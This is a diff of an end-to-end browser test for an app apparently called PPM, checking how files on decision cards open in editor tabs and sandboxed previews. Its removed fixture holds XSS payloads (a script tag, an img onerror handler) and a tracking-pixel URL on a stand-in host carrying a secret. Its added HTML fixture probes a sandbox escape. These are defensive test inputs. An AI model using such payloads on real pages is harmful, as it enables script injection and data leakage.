@@ -1,18 +1,19 @@
-// End-to-end check that a file on a "Waiting on you" card opens in PPM in a tab (or, on a
-// desktop, a floating window), shown by the editor's own viewers rather than a full-screen page:
-//   1. A manager's needs_decision report attaches a Markdown note, a workbook, a CSV, a TypeScript
-//      file, a picture and a .docx (a card holds six) — all generated here, no customer data. The
-//      PDF tab is covered by `card-files.test.tsx` and `assistant-card-files-e2e.mjs`.
+// End-to-end check that Read on a file of a "Waiting on you" card opens an ordinary editor tab
+// (or, on a desktop, that tab in a floating window), with the editor's own viewers and toolbars:
+//   1. A manager's needs_decision report attaches a Markdown note, a workbook, a CSV, an HTML page,
+//      a picture and a .docx (a card holds six) — all generated here, no customer data. The
+//      Markdown stays in the project; every other file is then deleted.
 //   2. At 1440 and at 390: every row has its view button beside Download at the standard heights
 //      (28 / 26 px), and the desktop also a window button (24 px) the phone does not show.
-//      Read opens a tab: the Markdown rendered by the editor's preview in the cards' mode (no
-//      script, no image loaded), the workbook in the editor's sheet viewer (its sheets as tabs,
-//      cells from the server), the CSV as the editor's table (read-only), the .ts in Monaco
-//      (read-only), the .docx converted; Open the picture. Pressing Read twice
-//      keeps one tab. At 1440 the window button opens the workbook in a floating window while the
-//      cards stay on screen. At 390 the Telegram link (`/card-file/<id>`) opens the tab.
-//   3. Nothing is fetched from outside PPM and nothing in a file runs; Download still answers the
-//      original bytes as an attachment.
+//      Read on the Markdown opens the project's own file (Edit / Preview; at 1440 an edit is saved
+//      to the file). Read on the others opens PPM's copy, placed in the uploads folder, as a file
+//      outside any project: the HTML page with the editor's Code / Preview (its script runs in the
+//      preview's sandbox, not on PPM's origin), the workbook in the sheet viewer, the CSV as the
+//      editor's table, the .docx converted, the picture. Pressing Read twice keeps one tab. At 1440
+//      the window button opens the workbook in a floating window beside the cards. At 390 the
+//      Telegram link (`/card-file/<id>`) opens the Markdown in its project's editor.
+//   3. Nothing is fetched from outside PPM; Download still answers the original bytes as an
+//      attachment.
 //
 // Usage:
 //   PPM_ASSISTANT_WEB_DIR=<web build with Monaco staged> PPM_CARD_FILE_READ_SHOTS=<dir> \
@@ -128,26 +129,22 @@ const onboardingDone = () => {
   localStorage.setItem("ppm-onboarding-v1", JSON.stringify({ version: 1, status: "dismissed", familiarity: null, goal: null, currentStep: null, completed: [], skipped: [], projectName: null, sessionId: null }));
 };
 
-const MD = "for-sample.md", XL = "budget-sample.xlsx", CSV = "orders-sample.csv", TS = "login-as.ts", PNG = "poster.png", DOCX = "brief-sample.docx";
+const MD = "for-sample.md", XL = "budget-sample.xlsx", CSV = "orders-sample.csv", HTML = "activity-log-gap-audit.html", PNG = "poster.png", DOCX = "brief-sample.docx";
 await writeFile(join(alpha, "README.md"), "# Alpha\n");
 await writeFile(join(alpha, "docs", MD), [
   "# Notes for the sample budget", "", "Bản nháp cho **ngân sách mẫu**.", "",
-  "<script>window.__cardFileRan = 1</script>", "", "<img src=x onerror=\"window.__cardFileRan = 2\">", "",
-  "![tracking pixel](https://evil.example/pixel.png?k=secret)", "",
   "| Khoản | Tiền |", "|---|---|", "| Bút | 60.000 |", "",
   "```ts", "export const total = 255_000;", "```", "",
 ].join("\n"));
 await writeFile(join(alpha, "out", XL), workbook());
 await writeFile(join(alpha, "out", CSV), "Mã,Khách,Tổng\nA-001,\"Công ty Mẫu, chi nhánh 1\",1250000\nA-002,<i>Mẫu</i>,0012\n");
-await writeFile(join(alpha, "src", TS), [
-  "// Login as: the admin acts as a user, audited.",
-  "export interface LoginAs { adminId: string; userId: string; until: Date }",
-  "",
-  "export function startLoginAs(adminId: string, userId: string): LoginAs {",
-  "  const until = new Date(Date.now() + 30 * 60_000);",
-  "  return { adminId, userId, until };",
-  "}",
-  "",
+// A report page with its own script: it runs inside the preview's sandbox, never on PPM's origin.
+await writeFile(join(alpha, "out", HTML), [
+  "<!doctype html><html><head><title>Gap audit</title></head><body>",
+  "<h1>Activity log gap audit</h1>",
+  "<p>3 gaps found between 02:00 and 04:00.</p>",
+  "<script>document.body.dataset.ran = 'yes'; try { window.top.__cardFileRan = 1 } catch (e) {}</script>",
+  "</body></html>", "",
 ].join("\n"));
 await writeFile(join(alpha, "out", PNG), png(900, 1600, [99, 102, 241]));
 await writeFile(join(alpha, "docs", DOCX), docx());
@@ -207,7 +204,7 @@ try {
 
   // 1. The report puts six files on a "Waiting on you" card.
   const TITLE = "Budget sample: approve the numbers?";
-  const files = [`docs/${MD}`, `out/${XL}`, `out/${CSV}`, `src/${TS}`, `out/${PNG}`, `docs/${DOCX}`];
+  const files = [`docs/${MD}`, `out/${XL}`, `out/${CSV}`, `out/${HTML}`, `out/${PNG}`, `docs/${DOCX}`];
   await k.managerTurn("alpha", aChat, "f-read", [{ session: "report_to_assistant", args: {
     kind: "needs_decision", title: TITLE, body: "The files are attached. Approve to file them.", files,
   } }], `Report: ${TITLE}`);
@@ -216,9 +213,12 @@ try {
   await k.idle(aChat);
   const card = await k.cardOf("needs_decision", "Budget sample");
   assert.deepEqual(card.payload.files.map((x) => [x.name, x.kind]),
-    [[MD, "other"], [XL, "other"], [CSV, "other"], [TS, "other"], [PNG, "image"], [DOCX, "other"]]);
+    [[MD, "other"], [XL, "other"], [CSV, "other"], [HTML, "other"], [PNG, "image"], [DOCX, "other"]]);
   const idOf = (name) => card.payload.files.find((x) => x.name === name).id;
-  ok("a needs_decision card carries Markdown, .xlsx, .csv, .ts, a picture and a .docx");
+  // The Markdown stays in the project; every other file is gone, so its card opens PPM's copy.
+  const xlHash = createHash("sha256").update(readFileSync(join(alpha, "out", XL))).digest("hex");
+  for (const gone of [`out/${XL}`, `out/${CSV}`, `out/${HTML}`, `out/${PNG}`, `docs/${DOCX}`]) rmSync(join(alpha, gone));
+  ok("a needs_decision card carries Markdown, .xlsx, .csv, .html, a picture and a .docx; all but the Markdown then leave the project");
 
   // Nothing may be fetched from outside PPM while a card file is read.
   const outside = [];
@@ -227,7 +227,10 @@ try {
 
   const pxOf = (loc) => loc.evaluateAll((els) => els.map((b) => Math.round(b.getBoundingClientRect().height)).filter((h) => h > 0));
   const row = (rows, name) => rows.locator("[data-card-file]").filter({ hasText: name }).first();
-  const cardTab = (pg, mode) => pg.locator(`[data-card-file-tab=${mode}]:visible`).first();
+  /** The editor tab of PPM's copy of a card file, opened by its absolute path in the uploads folder. */
+  const copyTab = (pg, name) => pg.locator(`[data-tab-pool-id$="/card-files/${idOf(name)}/${name}"]:visible`).first();
+  /** A project file's editor tab, by its path in the project. */
+  const projectTab = (pg, path) => pg.locator(`[data-tab-pool-id="editor:${path}"]:visible`).first();
 
   /** Reads each file on the card in `pg` from a tab and screenshots it; `tag` is 1440 or 390. */
   async function readAll(pg, tag, px, tap) {
@@ -256,20 +259,30 @@ try {
     await pg.waitForTimeout(400);
     await rows.screenshot({ path: join(shotsDir, `${tag}-card-files.png`) });
 
-    // Markdown: the editor's preview, in the cards' mode.
+    // Markdown still in the project: the project's own editor tab, not PPM's copy.
     await press(row(rows, MD).locator("[data-card-file-open]"));
-    const md = cardTab(pg, "markdown");
-    await md.locator("h1").waitFor({ timeout: 30000 });
+    const md = projectTab(pg, `docs/${MD}`);
+    await md.locator("h1").first().waitFor({ timeout: 30000 });
     assert.equal(await md.locator("h1").first().textContent(), "Notes for the sample budget");
     assert.ok(await md.locator("table").count() >= 1, `${tag}: its table is a table`);
-    assert.equal(await md.locator("script, img").count(), 0, `${tag}: no script element and no image loaded on its own`);
-    assert.ok(await md.locator("[data-card-file-download]").isVisible(), `${tag}: Download stays in the tab`);
+    if (!tap) {
+      // The project editor's own toolbar: Edit / Preview, and the file is editable and saved.
+      await md.getByRole("button", { name: "Edit" }).click();
+      const lines = md.locator(".monaco-editor .view-lines");
+      await lines.waitFor({ timeout: 60000 });
+      await lines.click();
+      await pg.keyboard.press("Control+End");
+      await pg.keyboard.type("\nEdited from the card.");
+      await until(`${tag}: the edit is saved to the project file`, async () => readFileSync(join(alpha, "docs", MD), "utf8").includes("Edited from the card."), 15000, 200);
+      await md.getByRole("button", { name: "Preview" }).click();
+      await md.locator("p").filter({ hasText: "Edited from the card." }).waitFor({ timeout: 15000 });
+    }
     await pg.waitForTimeout(500);
-    await pg.screenshot({ path: join(shotsDir, `${tag}-read-markdown.png`) });
+    await pg.screenshot({ path: join(shotsDir, `ppm-249-${tag}-project-md.png`) });
 
     // The workbook: the editor's sheet viewer, cells read by the server.
     await press(row(await cardRows(), XL).locator("[data-card-file-open]"));
-    const xl = cardTab(pg, "sheet");
+    const xl = copyTab(pg, XL);
     await xl.locator("[data-cell=A1]").waitFor({ timeout: 30000 });
     assert.equal(await xl.locator("[data-cell=A1]").textContent(), "Khoản mục");
     assert.equal(await xl.locator("[data-cell=D2]").textContent(), "60000", `${tag}: a formula shows its saved value`);
@@ -282,44 +295,55 @@ try {
     await pg.waitForTimeout(300);
     await pg.screenshot({ path: join(shotsDir, `${tag}-read-xlsx-second-sheet.png`) });
 
-    // The CSV: the editor's table, read-only.
+    // The CSV: the editor's table.
     await press(row(await cardRows(), CSV).locator("[data-card-file-open]"));
-    const csv = cardTab(pg, "code");
+    const csv = copyTab(pg, CSV);
     const table = csv.locator("table");
     await table.waitFor({ timeout: 30000 });
     assert.deepEqual(await table.locator("thead th").allTextContents(), ["Mã", "Khách", "Tổng"]);
     const cells = await table.locator("tbody tr").evaluateAll((trs) => trs.map((tr) => [...tr.querySelectorAll("td")].map((td) => td.textContent)));
     assert.deepEqual(cells, [["A-001", "Công ty Mẫu, chi nhánh 1", "1250000"], ["A-002", "<i>Mẫu</i>", "0012"]]);
-    await press(table.locator("tbody td").first());
-    assert.equal(await table.locator("textarea").count(), 0, `${tag}: a cell does not turn into an editor`);
     await pg.waitForTimeout(300);
     await pg.screenshot({ path: join(shotsDir, `${tag}-read-csv.png`) });
 
-    // Code: Monaco, read-only.
-    await press(row(await cardRows(), TS).locator("[data-card-file-open]"));
-    const code = cardTab(pg, "code");
-    await code.locator(".monaco-editor .view-lines").waitFor({ timeout: 60000 });
+    // HTML, PPM's copy: the editor's HTML toolbar, the page in the preview's sandbox.
+    await press(row(await cardRows(), HTML).locator("[data-card-file-open]"));
+    const page249 = copyTab(pg, HTML);
+    const bar = page249.locator('[role=toolbar][aria-label="HTML preview"]');
+    await bar.waitFor({ timeout: 30000 });
+    const frameEl = page249.locator('iframe[title="HTML preview"]');
+    await frameEl.waitFor({ timeout: 30000 });
+    assert.equal(await frameEl.getAttribute("sandbox"), "allow-scripts", `${tag}: the page is sandboxed`);
+    assert.match(await frameEl.getAttribute("src"), /^\/api\/html-preview\/content\//, `${tag}: served by the preview, never as a card download`);
+    const frame = page249.frameLocator('iframe[title="HTML preview"]');
+    await frame.locator("h1").filter({ hasText: "Activity log gap audit" }).waitFor({ timeout: 30000 });
+    await frame.locator("body[data-ran=yes]").waitFor({ timeout: 15000 });
+    assert.equal(await pg.evaluate(() => window.__cardFileRan), undefined, `${tag}: the page's script ran in its sandbox, not on PPM's origin`);
+    await pg.waitForTimeout(500);
+    await pg.screenshot({ path: join(shotsDir, `ppm-249-${tag}-card-html-preview.png`) });
+    await press(bar.getByRole("button", { name: "Code" }));
+    const code = page249.locator(".monaco-editor .view-lines");
+    await code.waitFor({ timeout: 60000 });
     // Monaco draws spaces as no-break spaces.
-    const codeText = async () => (await code.locator(".view-lines").textContent()).replace(/\u00a0/g, " ");
-    await until(`${tag}: the .ts file is in the editor`, async () => /export function startLoginAs/.test(await codeText()), 30000, 200);
-    await press(code.locator(".view-lines"));
-    await pg.keyboard.type("XYZ");
-    assert.ok(!/XYZ/.test(await codeText()), `${tag}: typing changes nothing`);
-    await until(`${tag}: coloured`, async () => (await code.locator(".view-lines span[class*=mtk]").count()) > 3, 30000, 200);
+    const codeText = async () => (await code.textContent()).replace(/\u00a0/g, " ");
+    await until(`${tag}: the page's source is in the editor`, async () => /<h1>Activity log gap audit<\/h1>/.test(await codeText()), 30000, 200);
     await pg.waitForTimeout(300);
-    await pg.screenshot({ path: join(shotsDir, `${tag}-read-code.png`) });
+    await pg.screenshot({ path: join(shotsDir, `ppm-249-${tag}-card-html-code.png`) });
+    await press(bar.getByRole("button", { name: "Preview" }));
+    await frameEl.waitFor({ timeout: 30000 });
 
     // Read twice keeps one tab.
-    const before = await pg.locator(`[data-tab-id="card-file:${idOf(TS)}"]`).count();
-    await press(row(await cardRows(), TS).locator("[data-card-file-open]"));
-    await cardTab(pg, "code").locator(".monaco-editor").waitFor({ timeout: 30000 });
-    assert.equal(await pg.locator(`[data-tab-id="card-file:${idOf(TS)}"]`).count(), before, `${tag}: one tab per file`);
+    const htmlTabs = () => pg.locator(`[data-tab-id$="/card-files/${idOf(HTML)}/${HTML}"]`).count();
+    const before = await htmlTabs();
+    await press(row(await cardRows(), HTML).locator("[data-card-file-open]"));
+    await copyTab(pg, HTML).locator('[role=toolbar][aria-label="HTML preview"]').waitFor({ timeout: 30000 });
+    assert.equal(await htmlTabs(), before, `${tag}: one tab per file`);
 
     // .docx and picture.
     await press(row(await cardRows(), DOCX).locator("[data-card-file-open]"));
-    await cardTab(pg, "document").locator(".docx-preview").filter({ hasText: "Brief for the sample budget" }).waitFor({ timeout: 30000 });
+    await copyTab(pg, DOCX).locator(".docx-preview").filter({ hasText: "Brief for the sample budget" }).waitFor({ timeout: 30000 });
     await press(row(await cardRows(), PNG).locator("[data-card-file-open]"));
-    await cardTab(pg, "image").locator("img").waitFor({ timeout: 15000 });
+    await copyTab(pg, PNG).locator("img").waitFor({ timeout: 15000 });
     await pg.waitForTimeout(400);
     await pg.screenshot({ path: join(shotsDir, `${tag}-view-picture.png`) });
 
@@ -336,11 +360,11 @@ try {
     assert.equal(res.status, 200);
     assert.match(res.disposition, /^attachment;/);
     assert.equal(res.type, "application/octet-stream");
-    assert.equal(res.hash, createHash("sha256").update(readFileSync(join(alpha, "out", XL))).digest("hex"));
+    assert.equal(res.hash, xlHash);
   }
 
   await readAll(page, "1440", 28, false);
-  ok("1440: Read opens a tab with the editor's viewers — Markdown (cards' mode), workbook (sheets as tabs, formula values), CSV table (read-only), .ts in Monaco (read-only), .docx, picture; one tab per file; buttons 28 px, window buttons 24 px; Download gives the original");
+  ok("1440: Read opens the Markdown still in its project in the project's editor (Edit / Preview, an edit saved to the file); the copies in ordinary editor tabs — HTML with Code / Preview (sandboxed), workbook, CSV table, .docx, picture; one tab per file; buttons 28 px, window buttons 24 px; Download gives the original");
 
   // 1440: the window button opens the workbook in a floating window, and the cards stay in view.
   {
@@ -348,7 +372,7 @@ try {
     const rows = page.locator("[data-card-files]:visible").first();
     await rows.waitFor({ timeout: 30000 });
     await row(rows, XL).locator("[data-card-file-window]").click();
-    const win = page.locator("[aria-roledescription=window]").filter({ has: page.locator("[data-card-file-tab=sheet]") }).first();
+    const win = page.locator("[aria-roledescription=window]").filter({ has: page.locator("[data-cell=A1]") }).first();
     await win.locator("[data-cell=A1]").waitFor({ timeout: 30000 });
     const box = await win.boundingBox();
     assert.ok(box && box.width < 1440 && box.height < 900, `the window is smaller than the screen (${JSON.stringify(box)})`);
@@ -368,14 +392,14 @@ try {
   await mob.goto(`${web}/`);
   await mob.evaluate((t) => localStorage.setItem("ppm-auth-token", t), await page.evaluate(() => localStorage.getItem("ppm-auth-token") ?? ""));
   await readAll(mob, "390", 26, true);
-  ok("390: the same in tabs, buttons 26 px, no window button");
+  ok("390: the same in editor tabs (project Markdown, HTML copy with Code / Preview), buttons 26 px, no window button");
 
-  // 390: the Telegram link opens the file's tab.
+  // 390: the Telegram link opens the file where it is: the Markdown in its project's editor.
   await mob.goto(`${web}/card-file/${idOf(MD)}`);
-  await cardTab(mob, "markdown").locator("h1").waitFor({ timeout: 30000 });
+  await projectTab(mob, `docs/${MD}`).locator("h1").first().waitFor({ timeout: 30000 });
   await mob.waitForTimeout(400);
   await mob.screenshot({ path: join(shotsDir, "390-telegram-link-opens-tab.png") });
-  ok("390: a Telegram card's /card-file/<id> link opens the file's tab");
+  ok("390: a Telegram card's /card-file/<id> link opens the Markdown in its project's editor");
 
   assert.deepEqual(outside, [], "nothing was fetched from outside PPM");
   ok("no request left PPM while the files were read");
